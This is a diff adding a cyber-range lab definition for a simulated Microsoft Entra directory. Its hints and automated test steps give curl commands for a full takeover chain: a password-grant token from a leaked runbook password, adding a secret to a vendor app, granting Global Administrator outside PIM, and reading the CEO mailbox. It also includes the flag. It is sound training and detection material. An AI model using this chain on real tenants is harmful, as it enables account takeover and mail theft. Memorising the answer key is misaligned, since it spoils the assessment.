@@ -1,0 +1,222 @@
+title: "Cloud Identity Path: ROPC Sign-In, App Secrets, and Global Administrator"
+category: authentication
+difficulty: advanced
+estimated_time: 75
+prerequisites:
+  - identity-1-2-oauth-oidc-sso
+# By completion students will be able to:
+learning_outcomes:
+  - Find a password exposed in a support runbook and obtain a token through the OAuth password grant
+  - Create an application and add a client secret to an existing vendor application
+  - Grant Global Administrator outside Privileged Identity Management and read an executive mailbox
+  - Explain why password-only sign-in and out-of-PIM role assignment bypass MFA and approval controls
+  - Write detection queries for ROPC sign-ins, credential additions, and non-PIM role assignments
+mapped_skills:
+  - identity_access
+  - incident_forensics
+assessment_criteria:
+  - Submit the correct flag.
+  - Pass every automated test step in the lab manifest.
+  - Write an incident timeline from the leaked runbook credential through the mailbox read.
+  - Write one KQL or Sigma rule for password-grant sign-ins that skip MFA and one for Global Administrator assignments outside PIM.
+analyst_finding_required: true
+learning_concepts:
+  - Microsoft Entra ID
+  - ROPC password grant
+  - application secrets
+  - Privileged Identity Management
+  - mailbox access
+  - cloud detection
+competency_tags:
+  - identity.entra_app_secrets
+  - identity.global_admin_pim
+  - identity.ropc
+  - forensics.detection
+defensive_skills:
+  - require_mfa
+  - block_legacy_and_password_grant_sign_in
+  - enforce_pim_for_privileged_roles
+  - restrict_app_credential_management
+  - audit_app_secret_additions
+  - remove_credentials_from_runbooks
+evidence_required:
+  - flag
+  - request_and_response
+  - detection_rule
+  - timeline
+  - interpretation
+  - report
+report_questions:
+  - Which leaked credential and grant type produced the first token without MFA?
+  - How did adding a secret to an existing application change what the attacker could reach?
+  - What does the evidence not prove about which mailboxes or applications were accessed?
+  - Which two Entra controls would have blocked the path before the mailbox read?
+  - What sign-in and audit log signals would you record before escalating?
+mitre_attack:
+  - tactic: Initial Access
+    technique: T1078.004
+    technique_name: Cloud Accounts
+    detection: Alert on successful password-grant sign-ins for interactive or helpdesk accounts and on sign-ins where MFA was not satisfied.
+  - tactic: Persistence
+    technique: T1098.001
+    technique_name: Additional Cloud Credentials
+    detection: Alert on Add service principal credentials and application creation events by non-automation accounts.
+  - tactic: Privilege Escalation
+    technique: T1098.003
+    technique_name: Additional Cloud Roles
+    detection: Alert on privileged role assignments that are not activated through PIM, especially Global Administrator.
+  - tactic: Collection
+    technique: T1114.002
+    technique_name: Remote Email Collection
+    detection: Alert on MailItemsAccessed operations from new applications or service principals.
+owner: "OpenCyberRange Curriculum"
+content_version: "1.0.0"
+reviewed_at: "2026-12-23"
+review_status: "authored 2026-12-23; static validation passed; live walkthrough pending"
+description: "An after-hours support runbook leaks a helpdesk password. Obtain a token with the password grant, create an app and add a secret to the vendor backup app, grant Global Administrator outside PIM, read the CEO mailbox, and write the detection rules."
+visibility: public
+week: 2
+flag: "OCR{3ntr4_r0pc_4pp_s3cr3t_p1m}"
+tools:
+  - browser
+  - terminal
+  - curl
+scenario: |
+  Trailline's identity team keeps an after-hours support runbook for the
+  helpdesk script. The runbook includes a service password that signs in to the
+  directory through the OAuth password grant (ROPC). The helpdesk account is
+  assigned the Application Administrator and Privileged Role Administrator
+  roles, and role assignments are not routed through Privileged Identity
+  Management.
+
+  You are reviewing the directory and audit logs from a suspected compromise.
+  Starting from the leaked runbook, obtain a token, create a test application,
+  add a credential to the vendor backup connector, grant Global Administrator
+  outside PIM, and read the executive mailbox to recover the assessment token.
+  Then write the incident timeline and the detections the security team should
+  deploy.
+
+  This is a safe, simulated target. The directory and mailbox are emulated in
+  the lab container with fictional training data.
+troubleshooting: "URL-encode the # in the runbook password as %23 in the token form. Pass the issued user token as Authorization: Bearer entra-user-helpdesk-7a1c to the directory and mailbox endpoints. The mailbox read is refused until helpdesk.temp is granted a role in the roleAssignments endpoint."
+defensive_takeaways: "Block password-only sign-in (ROPC) with Conditional Access and require MFA for every interactive and support account, especially privileged ones. Remove passwords from runbooks and use managed identities or workload identity federation for automation. Require PIM activation with approval and time limits for Global Administrator and other privileged roles. Restrict who can add application secrets, alert on credential additions and outside-PIM role assignments, and monitor MailItemsAccessed from new or unexpected applications."
+difficulty_evidence: "Static walkthrough of the simulated Entra token, directory, role, and mailbox endpoints and the lab test steps; live harness walkthrough not recorded; declared difficulty 'advanced' retained as provisional."
+difficulty_evidence_source: validator_and_static_walkthrough
+difficulty_evidence_sample: 1
+difficulty_evidence_quality: provisional
+difficulty_evidence_reviewed_at: "2026-12-23"
+workbook: "wiki/range/identity/CH_IAM01_Identity_And_Access/07_Entra_Apps_And_PIM/"
+
+hostnames:
+  - ip_offset: "96"
+    hostname: "entra-admin.lab"
+    description: "Simulated Entra admin center and Graph endpoints (HTTP 8080)"
+
+topology:
+  nodes:
+    - id: "entra"
+      label: "Trailline Entra admin center and directory API"
+      type: "server"
+      ip_offset: "96"
+      ports: [8080]
+      services: ["http"]
+      x: 1
+      y: 1
+
+hints:
+  - text: |
+      Open http://entra-admin.lab:8080 and read the after-hours support runbook.
+      It contains the helpdesk account password and the client id the script
+      uses.
+    unlock_after_minutes: 8
+
+  - text: |
+      Request a token with the password grant:
+
+      curl -s -X POST \
+        -d 'grant_type=password&client_id=04b07795-8ddb-461b-a2bf-1ab1b7b34d8d&username=helpdesk.temp&password=Helpdesk%232026&scope=https://graph.microsoft.com/.default' \
+        http://entra-admin.lab:8080/oauth2/token
+
+      Use the access_token as a bearer token for the directory API.
+    unlock_after_minutes: 15
+
+  - text: |
+      Create an application with POST /graph/applications and displayName
+      pentest-i200-test. Add a secret to the vendor backup connector with
+      POST /graph/applications/a79f1031-ecdd-40a2-a2b6-ee49af3f20bd/addPassword.
+    unlock_after_minutes: 28
+
+  - text: |
+      Grant Global Administrator to helpdesk.temp with POST
+      /graph/roleManagement/directory/roleAssignments (principal and role
+      form fields). Then read /admin/mailboxes/ceo/messages and check
+      /logs/incident for the audit trail.
+    unlock_after_minutes: 45
+
+test:
+  steps:
+    - name: "Directory admin health endpoint responds"
+      command: "curl -s -o /dev/null -w '%{http_code}' http://{target.entra}:8080/health"
+      expect: "200"
+      timeout: 20
+
+    - name: "The support runbook exposes the helpdesk account name"
+      command: >-
+        curl -s http://{target.entra}:8080/support/runbook |
+        grep -o 'helpdesk.temp' | head -n 1
+      expect: "helpdesk.temp"
+      timeout: 20
+
+    - name: "The password grant returns a user token without MFA"
+      command: >-
+        curl -s -X POST -d 'grant_type=password&client_id=04b07795-8ddb-461b-a2bf-1ab1b7b34d8d&username=helpdesk.temp&password=Helpdesk%232026&scope=https://graph.microsoft.com/.default'
+        http://{target.entra}:8080/oauth2/token | grep -o 'entra-user-helpdesk-7a1c'
+      expect: "entra-user-helpdesk-7a1c"
+      timeout: 20
+
+    - name: "The directory API rejects an anonymous request"
+      command: "curl -s -o /dev/null -w '%{http_code}' http://{target.entra}:8080/graph/users"
+      expect: "401"
+      timeout: 20
+
+    - name: "The helpdesk token creates a new application"
+      command: >-
+        curl -s -X POST -H 'Authorization: Bearer entra-user-helpdesk-7a1c'
+        --data-urlencode 'displayName=pentest-i200-test'
+        http://{target.entra}:8080/graph/applications |
+        grep -o '89be0609-5f55-4950-8fd2-46cb9f2497e7'
+      expect: "89be0609-5f55-4950-8fd2-46cb9f2497e7"
+      timeout: 20
+
+    - name: "The helpdesk token adds a secret to the vendor backup application"
+      command: >-
+        curl -s -X POST -H 'Authorization: Bearer entra-user-helpdesk-7a1c'
+        http://{target.entra}:8080/graph/applications/a79f1031-ecdd-40a2-a2b6-ee49af3f20bd/addPassword |
+        grep -o 'pentest-i251'
+      expect: "pentest-i251"
+      timeout: 20
+
+    - name: "Global Administrator is granted outside PIM"
+      command: >-
+        curl -s -X POST -H 'Authorization: Bearer entra-user-helpdesk-7a1c'
+        --data-urlencode 'principal=helpdesk.temp'
+        --data-urlencode 'role=Global Administrator'
+        http://{target.entra}:8080/graph/roleManagement/directory/roleAssignments |
+        grep -o 'Global Administrator'
+      expect: "Global Administrator"
+      timeout: 20
+
+    - name: "The audit log records the out-of-PIM role assignment"
+      command: >-
+        curl -s http://{target.entra}:8080/logs/incident |
+        grep -o 'outside PIM' | head -n 1
+      expect: "outside PIM"
+      timeout: 20
+
+    - name: "The executive mailbox read returns the assessment token"
+      command: >-
+        curl -s -H 'Authorization: Bearer entra-user-helpdesk-7a1c'
+        http://{target.entra}:8080/admin/mailboxes/ceo/messages |
+        grep -o 'OCR{[^}]*}'
+      expect: "OCR{3ntr4_r0pc_4pp_s3cr3t_p1m}"
+      timeout: 20
